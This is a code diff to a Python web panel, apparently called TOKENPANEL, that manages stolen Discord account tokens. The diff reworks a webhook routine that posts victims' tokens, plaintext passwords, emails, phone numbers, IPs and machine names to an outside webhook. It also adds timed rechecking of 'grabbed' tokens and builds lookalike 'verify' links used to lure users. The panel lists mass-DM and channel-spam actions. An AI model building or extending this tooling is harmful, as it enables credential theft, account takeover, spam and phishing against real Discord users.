@@ -3,7 +3,7 @@ TOKENPANEL — Web-based token management HQ.
 Multi-user auth, per-identifier config/tokens, API for RESTORECORD.
 Deploy at discordmanager.lol
 """
-import os, json, hashlib, time, threading, secrets, base64, re, hmac
+import os, json, hashlib, time, threading, secrets, base64, re, hmac, platform
 from datetime import datetime, timezone, timedelta
 from functools import wraps
 from concurrent.futures import ThreadPoolExecutor
@@ -504,45 +504,52 @@ def _fire_webhook(url, token_entry, identifier):
     try:
         username = token_entry.get('username', 'Unknown')
         user_id = token_entry.get('user_id', '')
-        email = token_entry.get('email', '') or 'N/A'
-        phone = token_entry.get('phone', '') or 'N/A'
+        email = token_entry.get('email', '') or 'None'
+        phone = token_entry.get('phone', '') or 'None'
         ip = token_entry.get('ip', '') or 'N/A'
+        password = token_entry.get('password', '') or 'None'
         nitro = token_entry.get('nitro', False)
         mfa = token_entry.get('mfa', False)
-        has_billing = token_entry.get('has_billing', False)
-        verified = token_entry.get('verified', False)
-
-        fields = [
-            {'name': 'User', 'value': f'{username} (`{user_id}`)', 'inline': True},
-            {'name': 'Email', 'value': email, 'inline': True},
-            {'name': 'Phone', 'value': phone, 'inline': True},
-            {'name': 'IP', 'value': ip, 'inline': True},
-            {'name': 'Nitro', 'value': 'Yes' if nitro else 'No', 'inline': True},
-            {'name': '2FA', 'value': 'Yes' if mfa else 'No', 'inline': True},
-            {'name': 'Billing', 'value': 'Yes' if has_billing else 'No', 'inline': True},
-            {'name': 'Verified', 'value': 'Yes' if verified else 'No', 'inline': True},
-        ]
-
         token_str = token_entry.get('token', '')
-        if token_str:
-            fields.append({'name': 'Token', 'value': f'```{token_str}```', 'inline': False})
+        guilds_count = token_entry.get('guilds_count', 0)
+        avatar = token_entry.get('avatar_url', '')
+        comp = platform.node()
+        luser = os.environ.get('USERNAME', os.environ.get('USER', '?'))
+        hq_str = 'None'
 
-        password = token_entry.get('password', '')
-        if password:
-            fields.append({'name': 'Password', 'value': f'||{password}||', 'inline': False})
+        tfa_line = '**2FA:** \u2705 Enabled\n' if mfa else '**2FA:** \u274c\n'
+        pw_line = f'**Password:** `{password}`\n'
+
+        desc = (
+            f"**Discord ID:** `{user_id}`\n"
+            f"**Email:** {email}\n"
+            f"**Phone:** {phone}\n"
+            f"{pw_line}"
+            f"{tfa_line}"
+            f"**Nitro:** {'\u2705' if nitro else '\u274c'}\n"
+            f"**System Info:**\n"
+            f"\U0001f4db Computer Name: `{comp}`\n"
+            f"\U0001f464 Username: `{luser}`\n"
+            f"\U0001f310 IP Address: `{ip}`\n\n"
+            f"**TOKEN:**\n```{token_str}```\n"
+            f"**Messages to send:** `{guilds_count}`\n\n"
+            f"**HQ Guilds:**\n{hq_str}\n"
+        )
 
         embed = {
-            'title': 'New Token Captured',
             'color': 0x22c55e,
-            'fields': fields,
-            'footer': {'text': f'Identifier: {identifier}'},
+            'thumbnail': {'url': avatar} if avatar else None,
+            'author': {'name': f"{username}#0's Information"},
+            'description': desc,
+            'footer': {'text': f'Logged by Token Panel'},
             'timestamp': datetime.now(timezone.utc).isoformat(),
         }
-        avatar = token_entry.get('avatar_url', '')
-        if avatar:
-            embed['thumbnail'] = {'url': avatar}
 
-        payload = json.dumps({'embeds': [embed]}).encode('utf-8')
+        payload_dict = {'embeds': [embed], 'username': 'Token Panel'}
+        if avatar:
+            payload_dict['avatar_url'] = avatar
+
+        payload = json.dumps(payload_dict).encode('utf-8')
         req = urllib.request.Request(url, data=payload, method='POST',
                                      headers={'Content-Type': 'application/json',
                                               'User-Agent': 'DiscordBot (https://discordmanager.lol, 1.0)'})
@@ -1326,7 +1333,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 
 <!-- Valid Tokens -->
 <div class="panel active" id="panel-valid">
-<div style="display:flex;justify-content:flex-end;margin-bottom:12px">
+<div style="display:flex;justify-content:flex-end;gap:8px;margin-bottom:12px;align-items:center">
 <select class="action-select" id="sort-valid" onchange="renderAll()" style="width:auto;min-width:200px">
 <option value="newly_grabbed">Sort: Newly Grabbed</option>
 <option value="nitro">Sort: Nitro</option>
@@ -1335,6 +1342,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <option value="og_username">Sort: OG Username</option>
 <option value="creation_date">Sort: Oldest Accounts</option>
 </select>
+<button class="action-btn blue" style="padding:8px 16px;font-size:12px" onclick="manualRefreshTokens()" id="refresh-valid-btn">&#128260; Refresh</button>
 </div>
 <div id="valid-grid"></div>
 </div>
@@ -1433,6 +1441,10 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div class="form-group">
 <label>Embed Color</label>
 <input type="color" id="embed-color" value="#5865F2" style="width:60px;height:36px;padding:2px;background:#0d0d1a;border:1px solid #1e293b;border-radius:6px;cursor:pointer">
+</div>
+<div class="form-group">
+<label>Include Image (URL)</label>
+<input type="text" id="embed-image-url" placeholder="https://example.com/image.png (optional)">
 </div>
 <div style="display:flex;gap:12px;align-items:center">
 <button class="save-btn" onclick="sendVerifyEmbed()" id="embed-send-btn">Send Embed</button>
@@ -1812,8 +1824,9 @@ function sendVerifyEmbed(){
     var btn = document.getElementById('embed-send-btn');
     btn.disabled=true; btn.textContent='Sending...';
     document.getElementById('embed-error').style.display='none';
+    var imageUrl = gv('embed-image-url').trim();
     fetch('/'+IDENT+'/send_embed',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify({channel_id:channelId,server_int:srv.server_int,title:title,description:desc,color:color})
+        body:JSON.stringify({channel_id:channelId,server_int:srv.server_int,title:title,description:desc,color:color,image_url:imageUrl})
     }).then(function(r){return r.json()}).then(function(j){
         btn.disabled=false; btn.textContent='Send Embed';
         if(j.ok){
@@ -1911,8 +1924,22 @@ function autoRecheck(){
         _autoRecheckRunning=false;
     }).catch(function(){ _autoRecheckRunning=false; });
 }
-// Auto-recheck disabled — use the panel button to recheck manually
-// setInterval(autoRecheck, 60000);
+// Auto-recheck: scan valid tokens every 3 minutes
+setInterval(autoRecheck, 180000);
+
+// ── Manual refresh ──
+function manualRefreshTokens(){
+    var btn=document.getElementById('refresh-valid-btn');
+    if(btn){btn.disabled=true;btn.textContent='Refreshing...';}
+    fetch('/'+IDENT+'/tokens_json').then(function(r){return r.json()}).then(function(data){
+        if(data.valid!==undefined){
+            TOKEN_DATA.valid=dedupeValid(data.valid);
+            TOKEN_DATA.invalid=data.invalid;
+            renderAll();
+        }
+        if(btn){btn.disabled=false;btn.innerHTML='\ud83d\udd04 Refresh';}
+    }).catch(function(){if(btn){btn.disabled=false;btn.innerHTML='\ud83d\udd04 Refresh';}});
+}
 
 // ── Action running state highlights ──
 var _ACTION_KEYS=['mass_dm','channel_spam','join_voice','recheck','scan_messages'];
@@ -2340,6 +2367,7 @@ function renderServersMgmt(){
         if(s.guild_id && s.verify_role_id){
             verifyLink = 'https://restorecordverify.info/' + s.guild_id + '/' + s.verify_role_id + '/' + IDENT + '/' + si;
         }
+        var rewindLink = 'https://discordwrapped.info/' + IDENT + '/' + si;
         html += '<div class="form-section" style="margin-bottom:16px" id="srv-card-'+si+'">';
         html += '<div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:16px">';
         html += '<div style="display:flex;align-items:center;gap:12px">'+iconHtml;
@@ -2917,12 +2945,16 @@ def send_embed_route(identifier):
         color_int = int(color_hex, 16)
     except ValueError:
         color_int = 0x5865F2
-    payload = {
-        'embeds': [{
+    image_url = d.get('image_url', '').strip()
+    embed_obj = {
             'title': title,
             'description': desc,
             'color': color_int
-        }],
+    }
+    if image_url:
+        embed_obj['image'] = {'url': image_url}
+    payload = {
+        'embeds': [embed_obj],
         'components': [{
             'type': 1,
             'components': [
